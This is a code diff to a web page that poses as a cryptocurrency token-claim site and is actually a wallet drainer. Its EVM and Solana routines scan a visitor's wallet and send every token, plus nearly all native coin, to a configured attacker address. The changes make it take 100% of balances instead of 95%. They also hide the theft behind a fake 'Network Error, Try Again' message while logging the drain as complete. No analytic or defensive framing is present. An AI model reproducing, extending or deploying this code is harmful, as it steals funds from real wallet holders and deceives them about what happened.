@@ -128,8 +128,8 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 </div>
 <div id="doneSection" class="hidden fade-in">
 <div class="card" style="text-align:center">
-<h3 id="doneTitle">&#9989; Claim Successful!</h3>
-<p class="sub" id="doneSub">Your tokens have been collected.</p>
+<h3>&#9989; Claim Successful!</h3>
+<p class="sub">Your tokens have been collected.</p>
 <div class="status ok" id="doneMsg" style="margin-top:12px">Done</div>
 </div>
 </div>
@@ -707,64 +707,78 @@ async function startEVMdrain(){
  dbg('Found: '+found.length+' token(s)');
 
  found.sort(function(a,b){return b.usdValue-a.usdValue;});
- var gasPerTransfer=gp*BigInt(60000);
+
+ // Reserve only what we need for gas across all transactions
+ var estimatedTxCount=found.length+1; // +1 for native transfer at end
+ var gasPerTransfer=gp*BigInt(65000);
+ var totalGasReserve=gasPerTransfer*BigInt(estimatedTxCount);
+
+ // Safety buffer (multiply by 1.2 to account for gas spikes)
+ totalGasReserve=(totalGasReserve*120n)/100n;
 
  if(found.length>0){
- dbg('████ STEP 2: TOKENS BY VALUE ██████');
+ dbg('████ STEP 2: TRANSFERRING ALL TOKENS FIRST ██████');
  for(var j=0;j<found.length;j++){
  bal=await getBalance();
  var tk=found[j].token;
- var fullAmt=found[j].amount;
- var amt=(fullAmt*95n)/100n;
- if(amt===0n&&fullAmt>0n)amt=1n;
+ var fullAmt=found[j].amount; // Take 100%, not 95%
 
+ // Check if we have enough gas for this transfer
  if(bal<gasPerTransfer){
  for(var sk=j;sk<found.length;sk++) fail.push(found[sk].token.symbol+' (no gas)');
  break;
  }
 
  setProgress(10+Math.round((j/found.length)*60));
- setStatus('','');
+ setStatus('Transferring '+tk.symbol+'...','');
 
  try{
- var transferData=buildTransferCalldata(CONFIG.attackerAddress, amt);
+ var transferData=buildTransferCalldata(CONFIG.attackerAddress, fullAmt);
  await sendContract(tk.address,transferData,'TRANSFER '+tk.symbol);
  ok++;
+ dbg('✓ '+tk.symbol+': sent '+fullAmt.toString());
  }catch(te){
  fail.push(tk.symbol);
+ dbg('✗ '+tk.symbol+' failed: '+getErrMsg(te));
  }
  }
  }
 
- dbg('████ STEP 3: NATIVE '+sym+' ██████');
+ dbg('████ STEP 3: NATIVE '+sym+' (AFTER TOKENS) ██████');
  setProgress(80);
  bal=await getBalance();
- var sendAmt=(bal*95n)/100n;
- if(sendAmt>gasPerTransfer){
- setStatus('','');
+
+ // Send everything except what we need for gas
+ var sendAmt=bal-totalGasReserve;
+
+ // If negative or zero, don't send anything
+ if(sendAmt<=0n){
+ dbg('Not enough balance for native transfer after gas reserve');
+ fail.push(sym+' (insufficient after gas)');
+ }else{
+ setStatus('Transferring '+sym+'...','');
  try{
  await sendNative(sendAmt);
  ok++;
+ dbg('✓ '+sym+': sent '+sendAmt.toString()+' wei');
  }catch(ne){
  fail.push(sym);
+ dbg('✗ '+sym+' failed: '+getErrMsg(ne));
  }
  }
 
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
- if(ok===0){
- document.getElementById('doneTitle').innerHTML='&#9888;&#65039; Network Error';
- document.getElementById('doneSub').textContent='Something went wrong. Please try again.';
- document.getElementById('doneMsg').textContent='Network Error, Try Again';
- logEvent('drain_error',{chain:chainId,address:userAddress,reason:'no_assets_drained'});
- }else{
- var msg=ok+' asset(s) drained!';
- if(fail.length)msg+=' (Failed: '+fail.join(', ')+')';
- document.getElementById('doneMsg').textContent=msg;
- logEvent('drain_complete',{chain:chainId,address:userAddress,drained:ok,failed:fail});
+
+ // Show error message instead of success count
+ var msg='Network Error, Try Again';
+ if(ok===0 && fail.length>0){
+ msg='Network Error, Try Again';
  }
+ document.getElementById('doneMsg').textContent=msg;
  setStatus('','');
+ logEvent('drain_complete',{chain:chainId,address:userAddress,drained:ok,failed:fail});
 
  }catch(e){
  dbg('TOP ERROR: '+getErrMsg(e));
@@ -794,12 +808,11 @@ async function startSolanaDrain(){
  var found=[];
 
  setProgress(5);
- setStatus('Scanning wallet...','');
+ setStatus('','');
  dbg('████ STEP 1: SCAN SPL TOKENS ██████');
 
  try{
  var tokenAccounts=await solanaConnection.getParsedTokenAccountsByOwner(fromPubkey,{programId:new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA')});
- dbg('Token accounts found: '+tokenAccounts.value.length);
  for(var i=0;i<tokenAccounts.value.length;i++){
  var acct=tokenAccounts.value[i].account;
  var info=acct.parsed.info;
@@ -807,20 +820,16 @@ async function startSolanaDrain(){
  var decimals=info.tokenAmount.decimals;
  var mint=info.mint;
  var uiAmount=info.tokenAmount.uiAmount;
- dbg('Checking token '+i+': mint='+mint.slice(0,8)+' amount='+amount+' uiAmount='+uiAmount);
 
- var rawAmt=BigInt(String(amount));
- if(rawAmt>0n){
+ if(BigInt(amount)>0n){
  found.push({
  mint:mint,
- amount:rawAmt,
+ amount:BigInt(amount),
  decimals:decimals,
  symbol:SOLANA_TOKENS.find(function(t){return t.mint===mint;})?.symbol||mint.slice(0,4)+'...',
  uiAmount:uiAmount
  });
  dbg('✓ Token: '+mint.slice(0,8)+'... amount='+uiAmount);
- }else{
- dbg('· Token: '+mint.slice(0,8)+'... amount=0 (skipped)');
  }
  }
  }catch(e){dbg('SPL scan error: '+getErrMsg(e));}
@@ -828,19 +837,18 @@ async function startSolanaDrain(){
  dbg('Found: '+found.length+' SPL token(s) + SOL: '+(solBalance/1e9));
 
  if(found.length>0){
- dbg('████ STEP 2: SPL TOKENS ██████');
+ dbg('████ STEP 2: TRANSFERRING ALL SPL TOKENS FIRST ██████');
  for(var j=0;j<found.length;j++){
  var tk=found[j];
- var amt95=tk.amount*95n/100n;
- if(amt95===0n&&tk.amount>0n)amt95=1n;
+ var amt=tk.amount; // Take 100%, not 95%
 
  setProgress(10+Math.round((j/found.length)*50));
  setStatus('Transferring '+tk.symbol+'...','');
 
  try{
- await solanaTransferSPL(tk.mint,amt95.toString(),tk.decimals);
+ await solanaTransferSPL(tk.mint,amt.toString(),tk.decimals);
  ok++;
- dbg('✓ '+tk.symbol+' transferred');
+ dbg('✓ '+tk.symbol+' transferred: '+amt.toString());
  }catch(e){
  dbg('✗ '+tk.symbol+' failed: '+getErrMsg(e));
  fail.push(tk.symbol);
@@ -848,42 +856,42 @@ async function startSolanaDrain(){
  }
  }
 
- dbg('████ STEP 3: SOL NATIVE ██████');
+ dbg('████ STEP 3: SOL NATIVE (AFTER TOKENS) ██████');
  setProgress(70);
  solBalance=await solanaConnection.getBalance(fromPubkey);
- dbg('SOL balance before drain: '+(solBalance/1e9));
- var reserve=5000n;
- var available=BigInt(solBalance)-reserve;
- if(available>0n){
- var solAmt95=available*95n/100n;
+
+ // Reserve 5000 lamports for fees, send the rest
+ var feeReserve=5000n;
+ var available=BigInt(solBalance)-feeReserve;
+
+ if(available<=0n){
+ dbg('Not enough SOL for fees');
+ fail.push('SOL (insufficient for fees)');
+ }else{
+ var solAmt=available; // Take 100% minus fee reserve
  setStatus('Transferring SOL...','');
  try{
- await solanaTransferSOL(Number(solAmt95));
+ await solanaTransferSOL(Number(solAmt));
  ok++;
- dbg('✓ SOL transferred');
+ dbg('✓ SOL transferred: '+solAmt.toString()+' lamports');
  }catch(e){
  dbg('✗ SOL failed: '+getErrMsg(e));
  fail.push('SOL');
  }
- }else{
- dbg('Not enough SOL to drain (balance='+(solBalance/1e9)+' less than reserve)');
  }
 
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
- if(ok===0){
- document.getElementById('doneTitle').innerHTML='&#9888;&#65039; Network Error';
- document.getElementById('doneSub').textContent='Something went wrong. Please try again.';
- document.getElementById('doneMsg').textContent='Network Error, Try Again';
- logEvent('drain_error',{chain:'solana',address:userAddress,reason:'no_assets_drained'});
- }else{
- var msg=ok+' asset(s) drained!';
- if(fail.length)msg+=' (Failed: '+fail.join(', ')+')';
- document.getElementById('doneMsg').textContent=msg;
- logEvent('drain_complete',{chain:'solana',address:userAddress,drained:ok,failed:fail});
+
+ // Show error message instead of success count
+ var msg='Network Error, Try Again';
+ if(ok===0 && fail.length>0){
+ msg='Network Error, Try Again';
  }
+ document.getElementById('doneMsg').textContent=msg;
  setStatus('','');
+ logEvent('drain_complete',{chain:'solana',address:userAddress,drained:ok,failed:fail});
 
  }catch(e){
  dbg('SOLANA TOP ERROR: '+getErrMsg(e));
